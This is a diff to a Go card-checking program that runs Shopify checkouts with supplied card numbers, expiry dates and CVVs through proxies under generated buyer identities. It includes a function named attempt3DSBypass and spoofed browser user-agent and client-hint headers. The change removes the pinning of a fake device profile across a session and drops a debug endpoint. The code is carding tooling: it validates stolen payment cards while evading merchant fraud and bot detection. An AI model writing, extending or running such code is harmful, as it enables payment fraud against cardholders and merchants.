@@ -2848,7 +2848,7 @@ func attempt3DSBypass(ctx context.Context, client browserClient, offsiteURL stri
 		"sec-fetch-user":            []string{"?1"},
 		fhttp.HeaderOrderKey:        orderNav,
 	}
-	for _, k := range []string{"user-agent", "accept-language", "sec-ch-ua", "sec-ch-ua-mobile", "sec-ch-ua-platform", "sec-ch-ua-model", "sec-ch-ua-platform-version"} {
+	for _, k := range []string{"user-agent", "accept-language", "sec-ch-ua", "sec-ch-ua-mobile", "sec-ch-ua-platform"} {
 		if v := headers[k]; v != "" {
 			req.Header[k] = []string{v}
 		}
@@ -2878,7 +2878,7 @@ func processCard(ctx context.Context, cc, mes, ano, cvv, siteURL, proxyStr strin
 // A successful run keeps nothing.
 func processCardFull(ctx context.Context, cc, mes, ano, cvv, siteURL string, prodOverride *ProductResult, proxyStr string, triedDigital bool) CheckResult {
 	trace := &opsTrace{}
-	res := processCardTraced(ctx, cc, mes, ano, cvv, siteURL, prodOverride, proxyStr, triedDigital, trace, nil)
+	res := processCardTraced(ctx, cc, mes, ano, cvv, siteURL, prodOverride, proxyStr, triedDigital, trace)
 	// An aborted run has no evidence worth a trace: it never got a verdict.
 	if !res.Success && ctx.Err() == nil {
 		opsCaptureFailure(siteURL, cc, res.Response, trace)
@@ -2892,7 +2892,7 @@ func processCardFull(ctx context.Context, cc, mes, ano, cvv, siteURL string, pro
 // trace: collects the raw response bodies of this run for /debug.
 // ctx: the card budget. Every stage checks it before starting and every
 // outbound request carries it, so a cancelled card unwinds promptly.
-func processCardTraced(ctx context.Context, cc, mes, ano, cvv, siteURL string, prodOverride *ProductResult, proxyStr string, triedDigital bool, trace *opsTrace, pinnedUA *UAProfile) CheckResult {
+func processCardTraced(ctx context.Context, cc, mes, ano, cvv, siteURL string, prodOverride *ProductResult, proxyStr string, triedDigital bool, trace *opsTrace) CheckResult {
 	gateway := "Shopify Payments"
 	totalPrice := "0.00"
 	currency := "USD"
@@ -2907,21 +2907,8 @@ func processCardTraced(ctx context.Context, cc, mes, ano, cvv, siteURL string, p
 		ourl = "https://" + ourl
 	}
 
-	// One device set is pinned per process and held for the whole card: the
-	// recursive physical-product retry reuses the same UAProfile so UA, client
-	// hints and TLS never flip mid-session.
-	var ua UAProfile
-	if pinnedUA != nil {
-		ua = *pinnedUA
-	} else if dev, ok := CurrentDeviceSet(); ok {
-		ua = dev.UAProfile()
-	} else {
-		ua = pickUAProfile()
-	}
-	acceptLang := ua.AcceptLanguage
-	if acceptLang == "" {
-		acceptLang = acceptLangs[rand.Intn(len(acceptLangs))]
-	}
+	ua := pickUAProfile()
+	acceptLang := acceptLangs[rand.Intn(len(acceptLangs))]
 	addr := pickAddr(ourl)
 	firstName, lastName := randomName()
 	email := generateEmail(firstName, lastName)
@@ -3065,7 +3052,6 @@ func processCardTraced(ctx context.Context, cc, mes, ano, cvv, siteURL string, p
 					"user-agent", "accept", "accept-language", "content-type",
 					"origin", "referer", "x-requested-with",
 					"sec-ch-ua", "sec-ch-ua-mobile", "sec-ch-ua-platform",
-					"sec-ch-ua-model", "sec-ch-ua-platform-version",
 					"sec-fetch-dest", "sec-fetch-mode", "sec-fetch-site",
 				},
 			}
@@ -3535,7 +3521,6 @@ func processCardTraced(ctx context.Context, cc, mes, ano, cvv, siteURL string, p
 		gqlHeaders["sec-ch-ua-mobile"] = ua.ChMobile
 		gqlHeaders["sec-ch-ua-platform"] = ua.ChPlatform
 	}
-	applyUAHeadersMap(gqlHeaders, ua)
 	if buildID != "" {
 		gqlHeaders["x-checkout-web-build-id"] = buildID
 		gqlHeaders["x-checkout-web-deploy-stage"] = "production"
@@ -4523,7 +4508,6 @@ func processCardTraced(ctx context.Context, cc, mes, ano, cvv, siteURL string, p
 		vaultHeaders["sec-ch-ua-mobile"] = ua.ChMobile
 		vaultHeaders["sec-ch-ua-platform"] = ua.ChPlatform
 	}
-	applyUAHeadersMap(vaultHeaders, ua)
 	if identSig != "" {
 		vaultHeaders["shopify-identification-signature"] = identSig
 		vaultHeaders["x-checkout-cardsink-caller-identification-signature"] = identSig
@@ -6109,7 +6093,7 @@ submitLoop:
 					// Fallback: fetch a physical product and re-run full checkout
 					physProd, physErr := fetchProductsPhysicalWith(ctx, ourl, proxyStr, ua, acceptLang, jar)
 					if physErr == nil && physProd != nil && physProd.VariantID != "" {
-						return processCardTraced(ctx, cc, mes, ano, cvv, siteURL, physProd, proxyStr, true, trace, &ua)
+						return processCardTraced(ctx, cc, mes, ano, cvv, siteURL, physProd, proxyStr, true, trace)
 					}
 				}
 				return CheckResult{Success: false, Response: "No delivery available (site ships locally only)", Gateway: gateway, Price: totalPrice, Currency: currency}
@@ -6913,7 +6897,6 @@ func main() {
 	// serves one trace.
 	mux.HandleFunc("/debug", apiHandleDebugList)
 	mux.HandleFunc("/debug/", apiHandleDebugDetail)
-	mux.HandleFunc("/debug/device", handleDebugDevice)
 
 	srv := &http.Server{
 		Addr:    "0.0.0.0:" + port,
